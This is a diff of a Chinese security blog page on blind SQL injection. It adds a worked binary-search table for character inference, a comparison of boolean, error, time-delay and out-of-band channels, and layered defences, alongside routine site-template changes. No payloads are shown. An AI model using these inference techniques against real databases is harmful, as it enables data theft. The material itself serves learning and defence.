+</tr>
+<tr>
+<td>2</td>
+<td><code>[80, 126]</code></td>
+<td><code>103</code> (<code>&#39;g&#39;</code>)</td>
+<td><code>109 &gt; 103</code></td>
+<td>True</td>
+<td><code>[104, 126]</code></td>
+</tr>
+<tr>
+<td>3</td>
+<td><code>[104, 126]</code></td>
+<td><code>115</code> (<code>&#39;s&#39;</code>)</td>
+<td><code>109 &gt; 115</code></td>
+<td>False</td>
+<td><code>[104, 115]</code></td>
+</tr>
+<tr>
+<td>4</td>
+<td><code>[104, 115]</code></td>
+<td><code>109</code> (<code>&#39;m&#39;</code>)</td>
+<td><code>109 &gt; 109</code></td>
+<td>False</td>
+<td><code>[104, 109]</code></td>
+</tr>
+<tr>
+<td>5</td>
+<td><code>[104, 109]</code></td>
+<td><code>106</code> (<code>&#39;j&#39;</code>)</td>
+<td><code>109 &gt; 106</code></td>
+<td>True</td>
+<td><code>[107, 109]</code></td>
+</tr>
+<tr>
+<td>6</td>
+<td><code>[107, 109]</code></td>
+<td><code>108</code> (<code>&#39;l&#39;</code>)</td>
+<td><code>109 &gt; 108</code></td>
+<td>True</td>
+<td><code>[109, 109]</code></td>
+</tr>
+<tr>
+<td>7</td>
+<td><code>[109, 109]</code></td>
+<td>—</td>
+<td>验证等于 <code>109</code></td>
+<td>收敛</td>
+<td>确定为 <code>&#39;m&#39;</code></td>
+</tr>
+</tbody></table>
+<p>在支持按位与运算（<code>&amp;</code>）的数据库中，也可直接提取字符的 8 个二进制位（每位 1 次请求，且天然支持并发无关位请求），同样保持每字节固定 8 次探测。</p>
+<h2 id="四类盲注通道对比与纵深防御"><a href="#四类盲注通道对比与纵深防御" class="headerlink" title="四类盲注通道对比与纵深防御"></a>四类盲注通道对比与纵深防御</h2><table>
+<thead>
+<tr>
+<th>观测通道</th>
+<th>触发前提</th>
+<th>单比特吞吐效率</th>
+<th>隐蔽性与噪声</th>
+<th>稳定性</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>布尔条件响应</td>
+<td>真假条件产生稳定的响应差异</td>
+<td>高（普通请求 RTT）</td>
+<td>较高（常规 200 请求，但频次集中）</td>
+<td>高</td>
+</tr>
+<tr>
+<td>条件报错</td>
+<td>异常透传为 500 或差异错误码</td>
+<td>高（普通请求 RTT）</td>
+<td>低（大量 500 易触发告警与日志激增）</td>
+<td>高</td>
+</tr>
+<tr>
+<td>时间延迟</td>
+<td>可执行休眠或受控重查询</td>
+<td>低（每个真分支阻塞数秒）</td>
+<td>中（慢查询日志与连接池监控易捕获）</td>
+<td>中（易受网络与负载抖动影响）</td>
+</tr>
+<tr>
+<td>带外交互（OOB）</td>
+<td>数据库具备 DNS&#x2F;HTTP 出口与对应权限</td>
+<td>极高（单次请求可外带数十字节）</td>
+<td>取决于内网 DNS 审计策略</td>
+<td>高（不受应用同步响应影响）</td>
+</tr>
+</tbody></table>
+<h3 id="分层防御策略"><a href="#分层防御策略" class="headerlink" title="分层防御策略"></a>分层防御策略</h3><ol>
+<li><strong>根本消除（查询结构与数据隔离）</strong>：盲注与有回显注入共享完全相同的代码根因。对全部 SQL 查询（包括 Cookie 分析、后台统计与异步任务）强制使用服务端预编译参数化查询，并对动态标识符实施严格白名单映射，即可一次性关闭所有四类观测通道。</li>
+<li><strong>数据库出口网络隔离</strong>：将数据库部署在禁止访问外部互联网的独立安全子网，通过防火墙与 DNS 策略阻断数据库进程对外发起的任意出站 DNS&#x2F;TCP&#x2F;UDP 连接，彻底封堵 OOB 外带链路。</li>
+<li><strong>运行期约束与监控告警</strong>：配置合理的 SQL 执行超时时间（如 <code>max_execution_time</code> &#x2F; <code>statement_timeout</code>）限制慢查询和休眠函数滥用；对异常高频的 500 响应、特定 Cookie&#x2F;参数上的高熵变化和慢查询尖峰建立告警；对认证凭据采用高强度慢哈希存储，即使底层发生只读数据泄漏也避免明文口令直接暴露。</li>
+</ol>
 <h2 id="参考资料"><a href="#参考资料" class="headerlink" title="参考资料"></a>参考资料</h2><ul>
 <li><a target="_blank" rel="noopener" href="https://portswigger.net/web-security/sql-injection/blind">PortSwigger: Blind SQL injection</a></li>
-<li><a target="_blank" rel="noopener" href="https://portswigger.net/web-security/sql-injection/cheat-sheet">PortSwigger SQL injection cheat sheet</a></li>
+<li><a target="_blank" rel="noopener" href="https://portswigger.net/web-security/sql-injection/cheat-sheet">PortSwigger: SQL injection cheat sheet</a></li>
+<li><a target="_blank" rel="noopener" href="https://owasp.org/www-community/attacks/Blind_SQL_Injection">OWASP: Blind SQL Injection</a></li>
 </ul>
 </article>
 <div class="article-footer">
@@ -153,28 +397,26 @@
   <div class="site-public-stats__inner">
     <p class="meta-line">© 2026 Wxi · 使用 Stellar 构建</p>
     <p class="meta-line meta-line--accent">
-      运营 <strong>952</strong> 天
+      运营 <strong>1,058</strong> 天
       
         <span class="sep">·</span>
         始于 2024-01-24
       
     </p>
     <p class="meta-line">
-      共发布 <strong>99</strong> 篇文章
+      共收录 <strong>175</strong> 篇公开文章
       <span class="sep">·</span>
-      累计 <strong>90,712</strong> 字
+      累计 <strong>317,842</strong> 字
     </p>
   </div>
 </footer>
-
 <div class="main-mask" onclick="sidebar.dismiss()"></div></div><aside class="l_right">
 <div class="widgets">
 
-<widget class="widget-wrapper toc" id="data-toc" collapse="false"><div class="widget-header dis-select"><span class="name">本文目录</span><a class="cap-action" onclick="sidebar.toggleTOC()" ><svg xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><path fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M10 6h11m-11 6h11m-11 6h11M4 6h1v4m-1 0h2m0 8H4c0-1 2-2 2-3s-1-1.5-2-1"/></svg></a></div><div class="widget-body"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%9D%A1%E4%BB%B6%E5%93%8D%E5%BA%94"><span class="toc-text">条件响应</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%8C%89%E5%AD%97%E7%AC%A6%E6%8E%A8%E6%96%AD%E6%95%B0%E6%8D%AE"><span class="toc-text">按字符推断数据</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%9D%A1%E4%BB%B6%E9%94%99%E8%AF%AF"><span class="toc-text">条件错误</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%9D%A1%E4%BB%B6%E6%97%B6%E9%97%B4%E5%BB%B6%E8%BF%9F"><span class="toc-text">条件时间延迟</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%B8%A6%E5%A4%96%E4%BA%A4%E4%BA%92"><span class="toc-text">带外交互</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E9%98%B2%E5%BE%A1"><span class="toc-text">防御</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%8F%82%E8%80%83%E8%B5%84%E6%96%99"><span class="toc-text">参考资料</span></a></li></ol></div><div class="widget-footer"><a class="top" onclick="util.scrollTop()"><svg xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><!-- Icon from Solar by 480 Design - https://creativecommons.org/licenses/by/4.0/ --><g fill="none" stroke="currentColor" stroke-linecap="round" stroke-width="1.5"><path stroke-linejoin="round" d="m9 15.5l3-3l3 3m-6-4l3-3l3 3"/><path d="M7 3.338A9.95 9.95 0 0 1 12 2c5.523 0 10 4.477 10 10s-4.477 10-10 10S2 17.523 2 12c0-1.821.487-3.53 1.338-5"/></g></svg><span>回到顶部</span></a></div></widget>
+<widget class="widget-wrapper toc" id="data-toc" collapse="false"><div class="widget-header dis-select"><span class="name">本文目录</span><a class="cap-action" onclick="sidebar.toggleTOC()" ><svg xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><path fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M10 6h11m-11 6h11m-11 6h11M4 6h1v4m-1 0h2m0 8H4c0-1 2-2 2-3s-1-1.5-2-1"/></svg></a></div><div class="widget-body"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%BE%A7%E4%BF%A1%E9%81%93%E9%A2%84%E8%A8%80%E6%9C%BA%E6%A8%A1%E5%9E%8B"><span class="toc-text">侧信道预言机模型</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%B8%83%E5%B0%94%E5%9E%8B%E6%9D%A1%E4%BB%B6%E5%93%8D%E5%BA%94"><span class="toc-text">布尔型条件响应</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%9D%A1%E4%BB%B6%E6%8A%A5%E9%94%99%E9%A2%84%E8%A8%80%E6%9C%BA"><span class="toc-text">条件报错预言机</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%9D%A1%E4%BB%B6%E6%97%B6%E9%97%B4%E5%BB%B6%E8%BF%9F%E9%A2%84%E8%A8%80%E6%9C%BA"><span class="toc-text">条件时间延迟预言机</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%B8%A6%E5%A4%96%E4%BA%A4%E4%BA%92%EF%BC%88OOB%EF%BC%89%E9%80%9A%E9%81%93"><span class="toc-text">带外交互（OOB）通道</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%AD%97%E7%AC%A6%E6%8E%A8%E6%96%AD%E4%B8%8E%E4%BA%8C%E5%88%86%E6%90%9C%E7%B4%A2%E5%A4%8D%E6%9D%82%E5%BA%A6"><span class="toc-text">字符推断与二分搜索复杂度</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%BA%BF%E6%80%A7%E6%89%AB%E6%8F%8F%E4%B8%8E%E4%BA%8C%E5%88%86%E6%90%9C%E7%B4%A2%E5%BC%80%E9%94%80%E5%AF%B9%E6%AF%94"><span class="toc-text">线性扫描与二分搜索开销对比</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%9B%9B%E7%B1%BB%E7%9B%B2%E6%B3%A8%E9%80%9A%E9%81%93%E5%AF%B9%E6%AF%94%E4%B8%8E%E7%BA%B5%E6%B7%B1%E9%98%B2%E5%BE%A1"><span class="toc-text">四类盲注通道对比与纵深防御</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%88%86%E5%B1%82%E9%98%B2%E5%BE%A1%E7%AD%96%E7%95%A5"><span class="toc-text">分层防御策略</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%8F%82%E8%80%83%E8%B5%84%E6%96%99"><span class="toc-text">参考资料</span></a></li></ol></div><div class="widget-footer"><a class="top" onclick="util.scrollTop()"><svg xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><!-- Icon from Solar by 480 Design - https://creativecommons.org/licenses/by/4.0/ --><g fill="none" stroke="currentColor" stroke-linecap="round" stroke-width="1.5"><path stroke-linejoin="round" d="m9 15.5l3-3l3 3m-6-4l3-3l3 3"/><path d="M7 3.338A9.95 9.95 0 0 1 12 2c5.523 0 10 4.477 10 10s-4.477 10-10 10S2 17.523 2 12c0-1.821.487-3.53 1.338-5"/></g></svg><span>回到顶部</span></a></div></widget>
 
-<widget class="widget-wrapper tagcloud"><div class="widget-header dis-select"><span class="name">标签索引</span></div><div class="widget-body fs14"><a href="/tags/C/" style="font-size: 15.64px;" class="tag -5">C++</a> <a href="/tags/C%E8%AF%AD%E8%A8%80/" style="font-size: 12px;" class="tag -0">C语言</a> <a href="/tags/DDL/" style="font-size: 12px;" class="tag -0">DDL</a> <a href="/tags/DML/" style="font-size: 12px;" class="tag -0">DML</a> <a href="/tags/DQL/" style="font-size: 12px;" class="tag -0">DQL</a> <a href="/tags/IDE/" style="font-size: 12px;" class="tag -0">IDE</a> <a href="/tags/IDEA/" style="font-size: 12px;" class="tag -0">IDEA</a> <a href="/tags/IO/" style="font-size: 13.45px;" class="tag -2">IO</a> <a href="/tags/JDBC/" style="font-size: 14.91px;" class="tag -4">JDBC</a> <a href="/tags/Java/" style="font-size: 20px;" class="tag -10">Java</a> <a href="/tags/Maven/" style="font-size: 12px;" class="tag -0">Maven</a> <a href="/tags/MyBatis/" style="font-size: 12px;" class="tag -0">MyBatis</a> <a href="/tags/MyBatis-Plus/" style="font-size: 12px;" class="tag -0">MyBatis-Plus</a> <a href="/tags/MySQL/" style="font-size: 14.18px;" class="tag -3">MySQL</a> <a href="/tags/SQL/" style="font-size: 13.45px;" class="tag -2">SQL</a> <a href="/tags/SQL%E6%B3%A8%E5%85%A5/" style="font-size: 16.36px;" class="tag -5">SQL注入</a> <a href="/tags/SSM/" style="font-size: 17.09px;" class="tag -6">SSM</a> <a href="/tags/Spring/" style="font-size: 14.91px;" class="tag -4">Spring</a> <a href="/tags/Spring-Boot/" style="font-size: 17.09px;" class="tag -6">Spring Boot</a> <a href="/tags/Spring-MVC/" style="font-size: 12px;" class="tag -0">Spring MVC</a> <a href="/tags/Visual-Studio/" style="font-size: 12px;" class="tag -0">Visual Studio</a> <a href="/tags/portswigger/" style="font-size: 18.55px;" class="tag -8">portswigger</a> <a href="/tags/%E5%86%85%E5%AD%98%E4%B8%8E%E7%BC%93%E5%AD%98/" style="font-size: 12px;" class="tag -0">内存与缓存</a> <a href="/tags/%E5%88%97%E8%A1%A8/" style="font-size: 12px;" class="tag -0">列表</a> <a href="/tags/%E5%89%8D%E7%AB%AF/" style="font-size: 12px;" class="tag -0">前端</a> <a href="/tags/%E5%8A%A8%E6%80%81%E6%95%B0%E7%BB%84/" style="font-size: 12px;" class="tag -0">动态数组</a> <a href="/tags/%E5%8D%95%E5%90%91%E9%93%BE%E8%A1%A8/" style="font-size: 12px;" class="tag -0">单向链表</a> <a href="/tags/%E5%8F%8C%E7%AB%AF%E9%98%9F%E5%88%97/" style="font-size: 12px;" class="tag -0">双端队列</a> <a href="/tags/%E5%9F%BA%E7%A1%80%E6%8A%80%E6%9C%AF/" style="font-size: 12px;" class="tag -0">基础技术</a> <a href="/tags/%E5%9F%BA%E7%A1%80%E8%AF%AD%E6%B3%95/" style="font-size: 17.82px;" class="tag -7">基础语法</a> <a href="/tags/%E5%A4%9A%E7%BA%BF%E7%A8%8B/" style="font-size: 14.18px;" class="tag -3">多线程</a> <a href="/tags/%E5%A4%9A%E8%A1%A8%E6%9F%A5%E8%AF%A2/" style="font-size: 12px;" class="tag -0">多表查询</a> <a href="/tags/%E5%AD%97%E7%AC%A6%E7%BC%96%E7%A0%81/" style="font-size: 12px;" class="tag -0">字符编码</a> <a href="/tags/%E5%B8%B8%E7%94%A8%E7%B1%BB/" style="font-size: 12.73px;" class="tag -1">常用类</a> <a href="/tags/%E5%BC%80%E5%8F%91%E5%B7%A5%E5%85%B7/" style="font-size: 12px;" class="tag -0">开发工具</a> <a href="/tags/%E5%BC%80%E5%8F%91%E6%B5%81%E7%A8%8B/" style="font-size: 12px;" class="tag -0">开发流程</a> <a href="/tags/%E6%95%B0%E5%AD%97%E7%BC%96%E7%A0%81/" style="font-size: 12px;" class="tag -0">数字编码</a> <a href="/tags/%E6%95%B0%E6%8D%AE%E7%BB%93%E6%9E%84/" style="font-size: 15.64px;" class="tag -5">数据结构</a> <a href="/tags/%E6%95%B0%E7%BB%84/" style="font-size: 12.73px;" class="tag -1">数组</a> <a href="/tags/%E6%9F%A5%E8%AF%A2/" style="font-size: 12px;" class="tag -0">查询</a> <a href="/tags/%E6%A0%88/" style="font-size: 12px;" class="tag -0">栈</a> <a href="/tags/%E6%B3%9B%E5%9E%8B/" style="font-size: 12px;" class="tag -0">泛型</a> <a href="/tags/%E7%94%9F%E6%B4%BB%E7%82%B9%E6%BB%B4/" style="font-size: 14.18px;" class="tag -3">生活点滴</a> <a href="/tags/%E7%BB%93%E6%9E%84%E5%AF%B9%E6%AF%94/" style="font-size: 12px;" class="tag -0">结构对比</a> <a href="/tags/%E7%BC%96%E7%A8%8B%E5%9F%BA%E7%A1%80/" style="font-size: 12px;" class="tag -0">编程基础</a> <a href="/tags/%E7%BC%96%E8%AF%91/" style="font-size: 12px;" class="tag -0">编译</a> <a href="/tags/%E7%BD%91%E7%BB%9C%E5%9F%BA%E7%A1%80/" style="font-size: 14.18px;" class="tag -3">网络基础</a> <a href="/tags/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/" style="font-size: 19.27px;" class="tag -9">网络安全</a> <a href="/tags/%E7%BD%91%E7%BB%9C%E7%BC%93%E5%AD%98%E6%AC%BA%E9%AA%97/" style="font-size: 15.64px;" class="tag -5">网络缓存欺骗</a> <a href="/tags/%E8%BF%9E%E6%8E%A5%E6%9F%A5%E8%AF%A2/" style="font-size: 12px;" class="tag -0">连接查询</a> <a href="/tags/%E9%93%BE%E6%8E%A5/" style="font-size: 12px;" class="tag -0">链接</a> <a href="/tags/%E9%93%BE%E8%A1%A8/" style="font-size: 13.45px;" class="tag -2">链表</a> <a href="/tags/%E9%93%BE%E8%A1%A8%E6%93%8D%E4%BD%9C/" style="font-size: 12px;" class="tag -0">链表操作</a> <a href="/tags/%E9%98%85%E8%AF%BB%E9%9A%8F%E7%AC%94/" style="font-size: 14.18px;" class="tag -3">阅读随笔</a> <a href="/tags/%E9%98%9F%E5%88%97/" style="font-size: 12px;" class="tag -0">队列</a> <a href="/tags/%E9%9A%8F%E7%AC%94/" style="font-size: 13.45px;" class="tag -2">随笔</a> <a href="/tags/%E9%9B%86%E5%90%88/" style="font-size: 15.64px;" class="tag -5">集合</a> <a href="/tags/%E9%9D%A2%E5%90%91%E5%AF%B9%E8%B1%A1/" style="font-size: 12px;" class="tag -0">面向对象</a> <a href="/tags/%E9%9D%B6%E5%9C%BA%E5%AE%9E%E9%AA%8C%E7%BB%83%E4%B9%A0/" style="font-size: 18.55px;" class="tag -8">靶场实验练习</a> <a href="/tags/%E9%A1%B9%E7%9B%AE%E5%AE%9E%E8%B7%B5/" style="font-size: 13.45px;" class="tag -2">项目实践</a></div></widget>
-</div>
-</aside><div class='float-panel'>
+<widget class="widget-wrapper tagcloud"><div class="widget-header dis-select"><span class="name">标签索引</span></div><div class="widget-body fs14"><a href="/tags/%E9%9D%B6%E5%9C%BA%E5%AE%9E%E9%AA%8C%E7%BB%83%E4%B9%A0/" style="font-size: 17.65px;" class="tag -7">靶场实验练习</a> <a href="/tags/%E7%BC%96%E8%AF%91%E4%B8%8E%E6%9E%84%E5%BB%BA/" style="font-size: 17.65px;" class="tag -7">编译与构建</a> <a href="/tags/%E5%93%88%E5%B8%8C%E4%B8%8E%E6%A0%91/" style="font-size: 12.47px;" class="tag -1">哈希与树</a> <a href="/tags/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C/" style="font-size: 13.88px;" class="tag -2">计算机网络</a> <a href="/tags/%E9%9D%A2%E5%90%91%E5%AF%B9%E8%B1%A1/" style="font-size: 16.71px;" class="tag -6">面向对象</a> <a href="/tags/%E6%A8%A1%E6%9D%BF%E4%B8%8E%E6%B3%9B%E5%9E%8B/" style="font-size: 13.41px;" class="tag -2">模板与泛型</a> <a href="/tags/%E5%86%85%E5%AD%98%E4%B8%8E%E6%8C%87%E9%92%88/" style="font-size: 14.35px;" class="tag -3">内存与指针</a> <a href="/tags/%E6%95%B0%E6%8D%AE%E7%BB%93%E6%9E%84/" style="font-size: 15.29px;" class="tag -4">数据结构</a> <a href="/tags/%E6%95%B0%E6%8D%AE%E5%BA%93%E5%86%85%E6%A0%B8/" style="font-size: 13.41px;" class="tag -2">数据库内核</a> <a href="/tags/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/" style="font-size: 19.06px;" class="tag -9">网络安全</a> <a href="/tags/%E7%BD%91%E7%BB%9C%E7%BC%93%E5%AD%98%E6%AC%BA%E9%AA%97/" style="font-size: 14.35px;" class="tag -3">网络缓存欺骗</a> <a href="/tags/%E7%B3%BB%E7%BB%9F%E7%AE%A1%E7%90%86/" style="font-size: 13.41px;" class="tag -2">系统管理</a> <a href="/tags/%E7%BA%BF%E6%80%A7%E7%BB%93%E6%9E%84/" style="font-size: 14.35px;" class="tag -3">线性结构</a> <a href="/tags/%E5%BC%82%E5%B8%B8%E4%B8%8E%E5%B9%B6%E5%8F%91/" style="font-size: 12.94px;" class="tag -1">异常与并发</a> <a href="/tags/cpp/" style="font-size: 19.53px;" class="tag -9">C++</a> <a href="/tags/cpp-basics/" style="font-size: 18.59px;" class="tag -8">C++基础</a> <a href="/tags/IO%E4%B8%8E%E6%B3%9B%E5%9E%8B/" style="font-size: 13.41px;" class="tag -2">IO与泛型</a> <a href="/tags/Java/" style="font-size: 20px;" class="tag -10">Java</a> <a href="/tags/Java%E5%B9%B6%E5%8F%91/" style="font-size: 14.82px;" class="tag -4">Java并发</a> <a href="/tags/Java%E5%9F%BA%E7%A1%80/" style="font-size: 17.18px;" class="tag -6">Java基础</a> <a href="/tags/Java%E9%9B%86%E5%90%88/" style="font-size: 15.29px;" class="tag -4">Java集合</a> <a href="/tags/JavaWeb/" style="font-size: 14.82px;" class="tag -4">JavaWeb</a> <a href="/tags/Linux/" style="font-size: 15.76px;" class="tag -5">Linux</a> <a href="/tags/Markdown/" style="font-size: 12px;" class="tag -0">Markdown</a> <a href="/tags/MyBatis/" style="font-size: 13.41px;" class="tag -2">MyBatis</a> <a href="/tags/MySQL/" style="font-size: 14.82px;" class="tag -4">MySQL</a> <a href="/tags/portswigger/" style="font-size: 18.12px;" class="tag -8">portswigger</a> <a href="/tags/pwn-college/" style="font-size: 12px;" class="tag -0">pwn.college</a> <a href="/tags/Shell/" style="font-size: 13.88px;" class="tag -2">Shell</a> <a href="/tags/Spring/" style="font-size: 15.29px;" class="tag -4">Spring</a> <a href="/tags/Spring-Boot/" style="font-size: 15.76px;" class="tag -5">Spring Boot</a> <a href="/tags/SQL/" style="font-size: 14.35px;" class="tag -3">SQL</a> <a href="/tags/SQL%E6%B3%A8%E5%85%A5/" style="font-size: 16.24px;" class="tag -5">SQL注入</a> <a href="/tags/SSM/" style="font-size: 15.76px;" class="tag -5">SSM</a> <a href="/tags/STL/" style="font-size: 13.88px;" class="tag -2">STL</a> <a href="/tags/Web%E5%AE%89%E5%85%A8/" style="font-size: 13.88px;" class="tag -2">Web安全</a></div></widget>
+</div></aside><div class='float-panel'>
   <button type='button' style='display:none' class='laptop-only rightbar-toggle mobile' onclick='sidebar.rightbar()'>
     <svg xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><path fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M10 6h11m-11 6h11m-11 6h11M4 6h1v4m-1 0h2m0 8H4c0-1 2-2 2-3s-1-1.5-2-1"/></svg>
   </button>
@@ -796,144 +1038,13 @@
 </script>
 
 <script>
-  function initInlineLocalSearch() {
-    const searchPath = `/search.json`;
-    const searchDataScript = `/search-data.js`;
-    if (typeof ctx !== 'undefined') {
-      ctx.search = { path: searchPath };
+  window.addEventListener('DOMContentLoaded', (event) => {
+    ctx.search = {
+      path: `/search.json`,
     }
-
-    const input = document.getElementById('search-input');
-    const wrapper = document.getElementById('search-wrapper');
-    const result = document.getElementById('search-result');
-    if (!input || !wrapper || !result) return;
-
-    let searchData = null;
-    let loading = null;
-
-    function loadSearchData() {
-      if (searchData) return Promise.resolve(searchData);
-      if (loading) return loading;
-      loading = new Promise((resolve) => {
-        if (Array.isArray(window.__BLOG_SEARCH_DATA__)) {
-          searchData = window.__BLOG_SEARCH_DATA__;
-          resolve(searchData);
-          return;
-        }
-
-        const script = document.createElement('script');
-        script.src = searchDataScript;
-        script.async = true;
-        script.onload = function() {
-          searchData = Array.isArray(window.__BLOG_SEARCH_DATA__) ? window.__BLOG_SEARCH_DATA__ : [];
-          resolve(searchData);
-        };
-        script.onerror = function() {
-          searchData = [];
-          resolve(searchData);
-        };
-        document.head.appendChild(script);
-      });
-      return loading;
-    }
-
-    function escapeRegExp(value) {
-      return value.replace(/[.*+?^${}()|[\]\\]/g, '\\$&');
-    }
-
-    function normalizePath(path) {
-      return String(path || '')
-        .replace(/^\/\//, '/')
-        .replace(/\/?index\.html$/, '/')
-        .replace(/\.html$/, '/');
-    }
-
-    function renderSearch(data) {
-      const query = input.value.trim().toLowerCase();
-      result.innerHTML = '';
-      if (!query) {
-        wrapper.setAttribute('searching', 'false');
-        wrapper.classList.remove('noresult');
-        return;
-      }
-
-      wrapper.setAttribute('searching', 'true');
-      const filter = input.getAttribute('data-filter') || '';
-      const keywords = query.split(/\s+/).filter(Boolean);
-      const hits = [];
-
-      data.forEach((item) => {
-        const itemPath = normalizePath(item.path);
-        if (filter && !itemPath.includes(filter)) return;
-
-        const title = (item.title || 'Untitled').trim();
-        const content = item.content || '';
-        const tags = Array.isArray(item.tags) ? item.tags.join(' ') : '';
-        const categories = Array.isArray(item.categories) ? item.categories.join(' ') : '';
-        const haystack = `${title} ${content} ${tags} ${categories}`.toLowerCase();
-
-        let rank = 0;
-        keywords.forEach((keyword) => {
-          if (haystack.includes(keyword)) rank += title.toLowerCase().includes(keyword) ? 3 : 1;
-        });
-        if (rank <= 0) return;
-
-        const lowerContent = content.toLowerCase();
-        let firstOccur = keywords.map(k => lowerContent.indexOf(k)).filter(i => i >= 0).sort((a, b) => a - b)[0] ?? 0;
-        const start = Math.max(0, firstOccur - 20);
-        const end = Math.min(content.length, firstOccur + 90);
-        let snippet = content.substring(start, end) || [tags, categories].filter(Boolean).join(' ');
-        const reg = new RegExp(keywords.map(escapeRegExp).join('|'), 'gi');
-        snippet = snippet.replace(reg, match => `<span class="search-keyword">${match}</span>`);
-
-        hits.push({ rank, title, path: itemPath, snippet });
-      });
-
-      if (hits.length === 0) {
-        wrapper.classList.add('noresult');
-        return;
-      }
-
-      hits.sort((a, b) => b.rank - a.rank);
-      const ul = document.createElement('ul');
-      ul.className = 'search-result-list';
-      hits.slice(0, 20).forEach((item) => {
-        const li = document.createElement('li');
-        const a = document.createElement('a');
-        a.href = item.path;
-        const title = document.createElement('span');
-        title.className = 'search-result-title';
-        title.textContent = item.title;
-        const p = document.createElement('p');
-        p.className = 'search-result-content';
-        p.innerHTML = item.snippet + '...';
-        a.appendChild(title);
-        a.appendChild(p);
-        li.appendChild(a);
-        ul.appendChild(li);
-      });
-      wrapper.classList.remove('noresult');
-      result.appendChild(ul);
-    }
-
-    function updateSearch() {
-      loadSearchData().then(renderSearch);
-    }
-
-    input.addEventListener('focus', updateSearch);
-    input.addEventListener('input', updateSearch);
-    input.addEventListener('keydown', (event) => {
-      if (event.key === 'Enter') event.preventDefault();
-    });
-  }
-
-  if (document.readyState === 'loading') {
-    window.addEventListener('DOMContentLoaded', initInlineLocalSearch);
-  } else {
-    initInlineLocalSearch();
-  }
-</script>
-<script>
+    utils.js('/js/search/local-search.js', { defer: true });
+  });
+</script><script>
   ctx.fancybox = {
     selector: `.timenode p>img`,
     css: `https://gcore.jsdelivr.net/npm/@fancyapps/ui@5.0/dist/fancybox/fancybox.css`,
